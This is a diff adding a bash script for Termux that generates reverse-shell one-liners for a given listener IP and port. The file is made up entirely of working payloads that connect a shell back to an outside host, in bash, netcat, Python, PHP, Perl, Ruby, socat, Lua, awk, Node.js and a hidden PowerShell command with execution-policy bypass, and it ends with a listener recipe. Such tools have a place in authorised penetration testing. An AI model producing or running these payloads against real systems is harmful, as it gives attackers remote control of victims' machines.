@@ -1,0 +1,37 @@
+#!/data/data/com.termux/files/usr/bin/bash
+# revshell — generate reverse-shell one-liners for a listener you control
+# Usage: revshell <ip> <port> [language]
+#        languages: all (default) | bash | sh | python | python3 | php | perl | ruby |
+#                   netcat | ncat | powershell | socat | lua | awk | nodejs | java | php8
+set -euo pipefail
+ip="${1:?usage: revshell <lhost> <lport> [lang]}"
+port="${2:?missing port}"
+lang="${3:-all}"
+
+emit() {
+  local name="$1"; shift
+  if [ "$lang" = "all" ] || [ "$lang" = "$name" ]; then
+    echo "---- $name ----"
+    echo "$@"
+    echo
+  fi
+}
+
+emit bash       "bash -i >& /dev/tcp/${ip}/${port} 0>&1"
+emit sh         "/bin/sh -i >& /dev/tcp/${ip}/${port} 0>&1"
+emit netcat     "nc -e /bin/sh ${ip} ${port}"
+emit ncat       "ncat ${ip} ${port} -e /bin/bash"
+emit nc-fifo    "rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc ${ip} ${port} >/tmp/f"
+emit python     "python -c 'import os,pty,socket;s=socket.socket();s.connect((\"${ip}\",${port}));[os.dup2(s.fileno(),f) for f in (0,1,2)];pty.spawn(\"/bin/bash\")'"
+emit python3    "python3 -c 'import os,pty,socket;s=socket.socket();s.connect((\"${ip}\",${port}));[os.dup2(s.fileno(),f) for f in (0,1,2)];pty.spawn(\"/bin/bash\")'"
+emit php        "php -r '\$sock=fsockopen(\"${ip}\",${port});exec(\"/bin/sh -i <&3 >&3 2>&3\");'"
+emit perl       "perl -e 'use Socket;\$i=\"${ip}\";\$p=${port};socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));if(connect(S,sockaddr_in(\$p,inet_aton(\$i)))){open(STDIN,\">&S\");open(STDOUT,\">&S\");open(STDERR,\">&S\");exec(\"/bin/sh -i\");};'"
+emit ruby       "ruby -rsocket -e 'c=TCPSocket.new(\"${ip}\",${port});while(cmd=c.gets);IO.popen(cmd,\"r\"){|io|c.print io.read}end'"
+emit socat      "socat TCP:${ip}:${port} EXEC:'bash -li',pty,stderr,setsid,sigint,sane"
+emit lua        "lua -e 'local s=require(\"socket\").tcp();s:connect(\"${ip}\",${port});while true do local c=s:receive();local f=io.popen(c,\"r\");local o=f:read(\"*a\");f:close();s:send(o);end'"
+emit awk        "awk 'BEGIN {s=\"/inet/tcp/0/${ip}/${port}\"; while(42) { do{ printf \"shell>\" |& s; s |& getline c; if(c){ while ((c |& getline) > 0) print \$0 |& s; close(c); } } while(c!=\"exit\") close(s); }}' /dev/null"
+emit nodejs     "node -e 'var net=require(\"net\"),cp=require(\"child_process\"),sh=cp.spawn(\"/bin/sh\",[]);var client=new net.Socket();client.connect(${port},\"${ip}\",function(){client.pipe(sh.stdin);sh.stdout.pipe(client);sh.stderr.pipe(client);});'"
+emit powershell "powershell -NoP -NonI -W Hidden -Exec Bypass -Command \"\$c=New-Object System.Net.Sockets.TCPClient('${ip}',${port});\$s=\$c.GetStream();[byte[]]\$b=0..65535|%{0};while((\$i=\$s.Read(\$b,0,\$b.Length)) -ne 0){;\$d=(New-Object -TypeName System.Text.ASCIIEncoding).GetString(\$b,0,\$i);\$sb=(iex \$d 2>&1 | Out-String );\$sb2=\$sb+'PS \' + (pwd).Path + '> \';\$sr=([text.encoding]::ASCII).GetBytes(\$sb2);\$s.Write(\$sr,0,\$sr.Length);\$s.Flush()};\$c.Close()\""
+emit php8       "php -r '\$s=stream_socket_client(\"tcp://${ip}:${port}\");fwrite(\$s,\"conn\\n\");while(true){\$c=fread(\$s,1024);fwrite(\$s,shell_exec(\$c));}'"
+
+echo "Listener recipe:  nc -lvnp ${port}    (or: socat -,raw,echo=0 TCP-LISTEN:${port})"
